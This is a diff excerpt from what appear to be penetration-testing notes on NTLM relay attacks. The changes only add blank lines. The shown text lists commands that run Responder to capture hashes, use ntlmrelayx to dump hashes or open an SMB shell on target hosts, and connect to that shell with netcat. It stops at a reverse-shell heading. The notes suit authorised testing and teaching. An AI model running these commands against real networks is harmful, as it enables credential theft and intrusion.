@@ -36,20 +36,26 @@ Change Responder.conf file
 ### Create list file of target IPs
 
 Run responder:
+
 `responder -I <interface> -dw`
 
 Run ntlmrelayx:
+
 • If local admin hash captured, hash dump returned
+
 `./ntlmrelayx.py -tf <path/to/targets/file> -smb2support`
 
 Interactive ntlmrelayx
+
 • Grants an SMB shell
+
 `./ntlmrelayx.py -tf <path/to/targets/file> -smb2support -i`
 
 Output will tell you a shell has been opened:
 [*] Started interactive SMB client shell via TCP on 127.0.0.1:11000
 
 Use netcat to connect
+
 `nc 127.0.0.1 <port specified>`
 
 ### Set up reverse shell
